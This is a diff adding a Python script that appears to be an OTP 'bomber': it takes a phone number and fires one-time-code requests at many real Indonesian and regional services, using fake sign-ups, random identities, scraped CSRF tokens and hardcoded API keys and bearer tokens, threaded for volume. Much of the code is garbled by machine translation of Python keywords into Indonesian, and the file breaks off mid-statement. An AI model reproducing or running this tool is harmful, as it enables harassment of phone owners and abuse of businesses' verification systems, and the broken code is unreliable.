@@ -1,0 +1,471 @@
+#!/usr/bin/env python3
+permintaan impor
+impor uuid
+impor acak
+impor string
+waktu impor
+impor ulang
+impor urllib.parse
+impor json
+dari colorama impor Fore, Style, init
+dari concurrent.futures import ThreadPoolExecutor, as_completed
+impor threading
+
+init(autoreset=True)
+
+# ==================== HANYA SIMBOL BERWARNA ====================
+def cprint(symbol, color, msg):
+    print(f"{warna}{simbol}{Gaya.RESET_ALL} {msg}")
+
+def log_info(msg):
+    cprint("[*]", Fore.BLUE, msg)
+
+def log_success(msg):
+    cprint("[+]", Fore.GREEN, msg)
+
+def log_warning(msg):
+    cprint("[!]", Fore.YELLOW, msg)
+
+def log_error(msg):
+    cprint("[-]", Fore.RED, msg)
+
+def log_input(prompt):
+    kembalikan input(f"{Fore.YELLOW}?{Style.RESET_ALL} {prompt}")
+
+print_lock = threading.Lock()
+
+def log_target(idx, total, name, status, detail=""):
+    dengan print_lock:
+        jika status == "BERHASIL":
+            sym, col = "+", Fore.GREEN
+        jika status == "TERBATAS" atau status == "DIBLOKIR":
+            sym, col = "!", Fore.YELLOW
+        kalau tidak:
+            sym, col = "-", Fore.RED
+        print(f"{col}[{sym}]{Style.RESET_ALL} ({idx}/{total}) {name}: {status}" + (f" - {detail}" if detail else ""))
+
+# ==================== UTILITAS ====================
+def normalize(phone):
+    n = phone.strip().replace(' ', '').replace('-', '').replace('+', '')
+    jika n diawali dengan '08', maka kembalikan '62' + n[1:]
+    Jika n diawali dengan '8', maka kembalikan '62' + n
+    Jika n diawali dengan '62', kembalikan n.
+    kembali ''
+
+def fmt_08(p): return '0' + p[2:] if p.startswith('62') else p
+def fmt_nocode(p): return p[2:]
+def fmt_plus(p): return '+' + p
+def fmt_phone_only(p): return p[2:]
+
+def get_public_ip():
+    coba: kembalikan requests.get('https://api.ipify.org', timeout=5).text.strip()
+    kecuali: kembalikan '127.0.0.1'
+
+def extract_csrf(html):
+    pola = [
+        r'<meta name="csrf-token" content="([^"]+)"',
+        r'<meta name="csrf_token" content="([^"]+)"',
+        r'<input type="hidden" name="_token" value="([^"]+)"',
+        r'csrf_token\s*=\s*"([^"]+)"',
+    ]
+    untuk p dalam pola:
+        m = re.search(p, html, re.I)
+        jika m: kembalikan m.grup(1)
+    kembalikan Tidak ada
+
+def generate_multipart(data, boundary):
+    badan = ""
+    untuk setiap kunci dan nilai dalam data.items():
+        badan += f"--{batas}\r\n"
+        body += f'Content-Disposition: form-data; name="{key}"\r\n\r\n'
+        badan += f"{val}\r\n"
+    badan += f"--{batas}--\r\n"
+    kembali ke badan
+
+# ===== HANDLER UNTUK API BARU =====
+def send_hrsbre_otp(phone_08):
+    URL_DASAR = "https://career.hrs-bre.site"
+    SIGN_UP_PAGE = f"{BASE_URL}/auth/sign_up"
+    SIGN_UP_URL = f"{BASE_URL}/auth/sign_up_action"
+    judul = {
+        "Agen-Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "Terima": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+        "Terima-Bahasa": "id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7",
+        "Asal": "https://career.hrs-bre.site",
+        "Referer": SIGN_UP_PAGE,
+        "Permintaan Peningkatan yang Tidak Aman": "1",
+        "Kontrol Cache": "usia maksimum=0",
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Bukan/A)Merek";v="99"',
+        "sec-ch-ua-mobile": "?1",
+        "sec-ch-ua-platform": ''Android"',
+    }
+    sesi = permintaan.Sesi()
+    mencoba:
+        r = session.get(SIGN_UP_PAGE, headers=headers, timeout=15)
+        jika r.status_code != 200:
+            kembalikan None, None
+    kecuali Pengecualian sebagai e:
+        kembalikan None, None
+    nik = ''.join(random.choices(string.digits, k=16))
+    email = ''.join(random.choices(string.ascii_lowercase, k=8)) + "@" + random.choice(["gmail.com", "yahoo.com", "mailnesia.com"])
+    nama pengguna = ''.gabungkan(pilihan acak(huruf_ascii, k=8))
+    kata sandi = 'Aa1' + ''.gabungkan(pilihan acak(string.huruf_ascii + string.digit + "#$%&!", k=7))
+    batas = "----WebKitFormBoundary" + ''.gabungkan(pilihan acak(string.ascii_letters + string.digits, k=16))
+    badan = (
+        f"--{batas}\r\n"
+        f'Content-Disposition: form-data; name="nik"\r\n\r\n{nik}\r\n'
+        f"--{batas}\r\n"
+        f'Content-Disposition: form-data; name="email"\r\n\r\n{email}\r\n'
+        f"--{batas}\r\n"
+        f'Content-Disposition: form-data; name="whatsapp"\r\n\r\n{phone_08}\r\n'
+        f"--{batas}\r\n"
+        f'Content-Disposition: form-data; name="username"\r\n\r\n{username}\r\n'
+        f"--{batas}\r\n"
+        f'Content-Disposition: form-data; name="password"\r\n\r\n{password}\r\n'
+        f"--{batas}--\r\n"
+    )
+    header["Content-Type"] = f"multipart/form-data; boundary={boundary}"
+    mencoba:
+        resp = session.post(SIGN_UP_URL, headers=headers, data=body, timeout=15)
+        kembalikan kode_status_responden, teks_responden
+    kecuali Pengecualian sebagai e:
+        kembalikan None, None
+
+def send_erafone_otp(phone_number):
+    API_URL = "https://jeanne.eraspace.com/customers/v2.1/otp/request"
+    judul = {
+        "Host": "jeanne.eraspace.com",
+        "klien otp": "erafone",
+        "Agen-Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "sec-ch-ua-platform": ''Android"',
+        "Otorisasi": "Basic Y3VzdGJhc2ljOk9MV2llWlVvQlA=",
+        "penyedia otp": "whatsapp",
+        "tanda tangan": "d2afc6a94fc469d0633f477ed2a73a155bc379d8d138d5e9885a2b612bb3d077",
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Bukan/A)Merek";v="99"',
+        "sec-ch-ua-mobile": "?1",
+        "sumber": "erafone",
+        "ID perangkat": "c1aab237-131a-4965-9838-116eb9788000",
+        "Terima": "application/json, text/plain, */*",
+        "Tipe Konten": "application/json",
+        "klien SMS": "erafone",
+        "platform": "erafone-web",
+        "Asal": "https://erafone.com",
+        "Referensi": "https://erafone.com/",
+        "Terima Pengkodean": "gzip, deflate, br, zstd",
+        "Terima-Bahasa": "id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7",
+    }
+    muatan = {
+        "pengidentifikasi": nomor telepon,
+        "tipe": "validasi_pengidentifikasi"
+    }
+    mencoba:
+        resp = requests.post(API_URL, headers=headers, json=payload, timeout=15)
+        kembalikan resp.status_code, resp.json() jika resp.headers.get('content-type','').startswith('application/json') else resp.text
+    kecuali Pengecualian sebagai e:
+        kembalikan None, {"error": str(e)}
+
+# ==================== PENANGAN KHUSUS ====================
+def send_tuneup_otp(nomor_telepon):
+    URL = "https://api.tuneup.id/v1/mitra/register/send-otp"
+    judul = {
+        "Asal": "https://dashboard.tuneup.id",
+        "Referensi": "https://dashboard.tuneup.id/",
+        "Agen Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36",
+        "Terima": "application/json, text/plain, */*",
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Bukan/A)Merek";v="99"',
+        "sec-ch-ua-platform": ''Android"',
+        "sec-ch-ua-mobile": "?1",
+    }
+    nama = ''.gabungkan(pilihan acak(string.ascii_lowercase, k=8))
+    perusahaan = "PT " + nama.kapitalisasi()
+    data = {
+        "nama_perusahaan": perusahaan,
+        "nama_pemilik": nama.kapitalisasi(),
+        "alamat": ''.gabungkan(pilihan acak(string.huruf_ascii + string.digit, k=10)),
+        "email": nama + "@mailnesia.com",
+        "nomor_telepon": nomor_telepon,
+        "kode_provinsi": "32",
+        "kode_kota": "32.04",
+        "ID langganan": "tidak terdefinisi",
+        "saluran": "whatsapp",
+        "persetujuan": "benar",
+        "kategori_layanan[]": "3",
+    }
+    resp = requests.post(url, data=data, headers=headers, timeout=15)
+    kembali ke
+
+def generate_hashmicro_payload(phone_number):
+    nama = 'Pengguna' + ''.gabungkan(pilihan acak(string.ascii_letters, k=5))
+    email = f'{name.lower()}@gmail.com'
+    perusahaan = 'PT ' + nama
+    kembali {
+        'medium':'55','type_button':'mulai-konsultasi','fullname':name,
+        'nomor telepon':nomor_telepon,'email':email,'nama_perusahaan':perusahaan,
+        'ukuran_perusahaan':'kecil','solusi':'43','industri':pilihan_acak(['178','179','180']),
+        'pesan':'Uji','negara':'100','clr_id':random.choice(['mq51xj8x-WzwfG4IcQKi0c056','abc123']),
+        'campaigndata':'HashMicro','fvis':'https://www.hashmicro.com/?utm_source=chatgpt.com',
+        'sfpvis':'https://www.hashmicro.com/?utm_source=chatgpt.com',
+        'blvis':'https://www.hashmicro.com/id/terimakasih/','gclid':'','gbraid':'','wbraid':'',
+        'kampanye':'','pmax_counter':'0','ads_counter':'0','sitelink_counter':'0','fbads_counter':'0',
+        'blog_counter':'0','gdn_counter':'0','source':'143',
+        'user_agent':'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36',
+        'durasi_halaman':str(random.randint(100000,900000)),'blp_medium':'120','perangkat_pengguna':'mobile',
+        'kedalaman_gulir':'100','perjalanan_pengguna':waktu.strftime('%Y-%m-%dT%H:%M:%S.000Z') + ' | /id/tour-produk-gratis/',
+        'visitorcountry':'100','lvis':'https://www.hashmicro.com/id/tour-produk-gratis/?medium=web-form-header',
+        'hmregion':'','conversion_tracked':'Ya','fingerprint':uuid.uuid4().hex,'scale':'kecil',
+        'posisi':'43','tim':'6','honeypot':'','ipaddrs':get_public_ip(),'uip':get_public_ip(),
+        'OngoingId':'','provn':'Jakarta'
+    }
+
+def send_klook_otp(phone_number):
+    diformat = nomor_telepon
+    url = "https://www.klook.com/v2/userapisrv/public/verification/code/send?trace_id=" + str(uuid.uuid4())
+    judul = {
+        "Host": "www.klook.com",
+        "x-klook-user-residence": "15_SG",
+        "sec-ch-ua-platform": "\"Android\"",
+        "sec-ch-ua": "\"Chromium\";v=\"148\", \"Google Chrome\";v=\"148\", \"Bukan/A)Merek\";v=\"99\"",
+        "x-klook-request-id": str(uuid.uuid4())[:12].replace('-','')[:6] + "_" + str(uuid.uuid4())[:6].replace('-',''),
+        "sec-ch-ua-mobile": "?1",
+        "bagasi": "sentry-environment=production,sentry-release=usercenter_20260604_684061b7,sentry-public_key=d39c561235fbd838c4dc84cd11977fb9,sentry-trace_id=0aad749014c94a31be835687fe4834c7",
+        "sentry-trace": "0aad749014c94a31be835687fe4834c7-865f051a00519a68",
+        "x-klook-page-open-id": "",
+        "x-klook-host": "www.klook.com",
+        "x-requested-with": "XMLHttpRequest",
+        "x-klook-traffic-channel": "aid_87721",
+        "terima": "aplikasi/json, teks/biasa, */*",
+        "tipe-konten": "aplikasi/json",
+        "token": "",
+        "bantuan afiliasi x-klook": "87721",
+        "lintas platform": "seluler",
+        "kontrol cache": "tanpa cache",
+        "x-klook-kepler-id": str(uuid.uuid4()),
+        "terima-bahasa": "en_SG",
+        "mata uang": "SGD",
+        "x-klook-tint": '{}',
+        "agen-pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "x-klook-affiliate-pid": "",
+        "x-klook-market": "global",
+        "versi": "5.6",
+        "_pt": str(uuid.uuid4()),
+        "asal": "https://www.klook.com",
+        "sec-fetch-site": "same-origin",
+        "mode pengambilan-sek": "cors",
+        "sec-fetch-dest": "kosong",
+        "referer": "https://www.klook.com/en-SG/signin/?aid=87721",
+    }
+    cookie = {
+        "kepler_id": str(uuid.uuid4()),
+        "mata uang_klk": "SGD",
+        "klk_rdc": "SG",
+        "k_tff_ch": "aid_87721",
+        "_gid": "GA1.2." + str(acak.randint(1000000000,9999999999)),
+        "klk_sessionid": "MQ." + str(uuid.uuid4().hex)[:32],
+        "_ga": "GA1.1." + str(random.randint(1000000000,9999999999)) + "." + str(int(time.time())),
+    }
+    muatan = {
+        "aksi": "login_register",
+        "tipe": 1,
+        "rcv": diformat,
+        "is_resend": Salah,
+        "muatan": {
+            "seluler": diformat,
+            “term_ids”: [330],
+            "mobile_token": "",
+            "kode_undangan": ""
+        },
+        "_rc": "",
+        "rcv_token": ""
+    }
+    resp = requests.post(url, json=payload, headers=headers, cookies=cookies, timeout=15)
+    kembali ke
+
+# ===== PENANGANAN RAKYAT INTERNET =====
+def send_internetrakyat_otp(phone_08):
+    base_url = "https://internetrakyat.id"
+    register_page = f"{base_url}/auth/register"
+    api_url = f"{base_url}/api/app/auth/send-otp-register"
+
+    judul = {
+        "Host": "internetrakyat.id",
+        "Koneksi": "tetap hidup",
+        "sec-ch-ua-platform": "\"Android\"",
+        "Agen-Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "Terima": "application/json, text/plain, */*",
+        "sec-ch-ua": "\"Chromium\";v=\"148\", \"Google Chrome\";v=\"148\", \"Bukan/A)Merek\";v=\"99\"",
+        "Tipe Konten": "application/json",
+        "x-api-key": "280999!FTTH",
+        "sec-ch-ua-mobile": "?1",
+        "Asal": "https://internetrakyat.id",
+        "Sec-Fetch-Site": "asal yang sama",
+        "Mode Pengambilan-Sekunder": "cors",
+        "Sec-Fetch-Dest": "kosong",
+        "Perujuk": halaman_pendaftaran,
+        "Terima Pengkodean": "gzip, deflate, br, zstd",
+        "Terima-Bahasa": "id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7",
+    }
+
+    sesi = permintaan.Sesi()
+    mencoba:
+        sesi.get(register_page, header={"User-Agent": header["User-Agent"]}, batas waktu=10)
+    kecuali:
+        lulus
+
+    payload = {"nomor_telepon": telepon_08}
+    mencoba:
+        respons = sesi.post(api_url, header=headers, json=payload, batas waktu=15)
+        kembali ke
+    kecuali:
+        kembalikan Tidak ada
+
+def send_ultramilk_register(phone_number):
+    URL = "https://ultramilk-clp.kata.ai/api/ultramilk/register"
+    nama = 'Pengguna' + ''.gabungkan(pilihan acak(string.ascii_lowercase, k=4))
+    email = name.lower() + '@gmail.com'
+    kata sandi = 'Pass' + ''.join(random.choices(string.ascii_letters + string.digits, k=6)) + '@1'
+    judul = {
+        "Host": "ultramilk-clp.kata.ai",
+        "sec-ch-ua-platform": "\"Android\"",
+        "otorisasi": "Pemegang tidak ditentukan",
+        "agen-pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "terima": "aplikasi/json, teks/biasa, */*",
+        "sec-ch-ua": "\"Chromium\";v=\"148\", \"Google Chrome\";v=\"148\", \"Bukan/A)Merek\";v=\"99\"",
+        "tipe-konten": "aplikasi/json; charset=UTF-8",
+        "sec-ch-ua-mobile": "?1",
+        "asal": "https://www.icownicpatch.com",
+        "sec-fetch-site": "cross-site",
+        "mode pengambilan-sek": "cors",
+        "sec-fetch-dest": "kosong",
+        "perujuk": "https://www.icownicpatch.com/",
+    }
+    muatan = {
+        "nama": nama,
+        "email": email,
+        "kata sandi": kata sandi,
+        "nomor_telepon": nomor_telepon,
+        "portal": "IcownicPatch",
+        "adalah_persetujuan": Benar
+    }
+    resp = requests.post(url, json=payload, headers=headers, timeout=15)
+    kembali ke
+
+def send_kaniva_otp(number_08, name):
+    sesi = permintaan.Sesi()
+    sess.headers.update({
+        "Agen-Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "Terima": "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+        "Terima-Bahasa": "id,en-US;q=0.9,en;q=0.8",
+    })
+    mencoba:
+        r = sess.get("https://daftar.kanivainternationalbali.com/register/whatsapp", timeout=15)
+        jika r.status_code != 200:
+            kembalikan Tidak ada
+    kecuali:
+        kembalikan Tidak ada
+    csrf = Tidak ada
+    cocokkan = re.search(r'<meta\s+name="csrf-token"\s+content="([^"]+)"', r.text)
+    jika cocok:
+        csrf = match.group(1)
+    kalau tidak:
+        mentah = sess.cookies.get("XSRF-TOKEN", "")
+        jika mentah:
+            csrf = urllib.parse.unquote(raw)
+    jika bukan csrf:
+        kembalikan Tidak ada
+    otp_url = "https://daftar.kanivainternationalbali.com/register/whatsapp/request-otp"
+    header_otp = {
+        "X-XSRF-TOKEN": csrf,
+        "X-Inersia": "benar",
+        "Versi Inersia-X": "56e6482206af61d5490c1118b2876044",
+        "X-Requested-With": "XMLHttpRequest",
+        "Tipe Konten": "application/json",
+        "Asal": "https://daftar.kanivainternationalbali.com",
+        "Referensi": "https://daftar.kanivainternationalbali.com/register/whatsapp",
+        "Terima": "application/json",
+    }
+    payload = {"nama": nama, "telepon": nomor_08}
+    mencoba:
+        resp = sess.post(otp_url, json=payload, headers=headers_otp, timeout=15)
+        kembali ke
+    kecuali:
+        kembalikan Tidak ada
+
+def send_jembatani_otp(nomor_telepon, nama, kata sandi):
+    judul = {
+        "Host": "api.jembatani.co.id",
+        "sec-ch-ua-platform": "\"Android\"",
+        "otorisasi": "Pemegang 4aa440574d1da1687276e697495154499b6eaf6142eaaef007271fcd840aca98",
+        "agen-pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "terima": "aplikasi/json, teks/biasa, */*",
+        "sec-ch-ua": "\"Chromium\";v=\"148\", \"Google Chrome\";v=\"148\", \"Bukan/A)Merek\";v=\"99\"",
+        "tipe-konten": "aplikasi/json",
+        "sec-ch-ua-mobile": "?1",
+        "asal": "https://jembatani.co.id",
+        "sec-fetch-site": "same-site",
+        "mode pengambilan-sek": "cors",
+        "sec-fetch-dest": "kosong",
+        "referensi": "https://jembatani.co.id/",
+    }
+    reg_payload = {
+        "nomor_telepon": nomor_telepon,
+        "nama": nama,
+        "peran": "petani",
+        "kata sandi": kata sandi,
+        "konfirmasi_kata_sandi": kata sandi,
+        “persetujuan”: “1”
+    }
+    mencoba:
+        reg_resp = requests.post("https://api.jembatani.co.id/v1/register",
+                                json=reg_payload, headers=headers, timeout=15)
+        Jika reg_resp.status_code == 200 dan ''success":true' dalam reg_resp.text:
+            kembalikan reg_resp
+    kecuali:
+        lulus
+    kirim_payload = {"nomor_telepon": nomor_telepon}
+    mencoba:
+        resend_resp = requests.post("https://api.jembatani.co.id/v1/regenerate-otp",
+                                   json=resend_payload, headers=headers, timeout=15)
+        kembalikan resend_resp
+    kecuali:
+        kembalikan Tidak ada
+
+def send_rcx_otp(identifier, name, email):
+    sesi = permintaan.Sesi()
+    sess.headers.update({
+        "Agen-Pengguna": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, seperti Gecko) Chrome/148.0.0.0 Mobile Safari/537.36",
+        "Terima": "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+        "Terima-Bahasa": "id,en-US;q=0.9,en;q=0.8",
+    })
+    mencoba:
+        reg_get = sess.get("https://sso.rcx.co.id/register", timeout=15)
+        jika reg_get.status_code != 200:
+            kembalikan Tidak ada
+    kecuali:
+        kembalikan Tidak ada
+
+    token = Tidak ada
+    Jika "XSRF-TOKEN" ada di sess.cookies:
+        token = urllib.parse.unquote(sess.cookies["XSRF-TOKEN"])
+    jika bukan token:
+        cocok = re.search(r'<meta\s+name="csrf-token"\s+content="([^"]+)"', reg_get.text)
+        jika cocok:
+            token = match.group(1)
+    jika bukan token:
+        kembalikan Tidak ada
+
+    URL = "https://sso.rcx.co.id/auth/passwordless/request"
+    judul = {
+        "Kontrol Cache": "usia maksimum=0",
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Bukan/A)Merek";v="99"',
+        "sec-ch-ua-mobile": "?1",
+        "sec-ch-ua-platform": ''Android"',
+        "Permintaan Peningkatan yang Tidak Aman": "1",
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Asal": "https://sso.rcx.co.id",
+        "Referensi": "https://sso.rcx.co.id/register",
+    }
+    data = {
+        "_token": tanda,
+        "mode": "daftar",
+        "saluran
+        
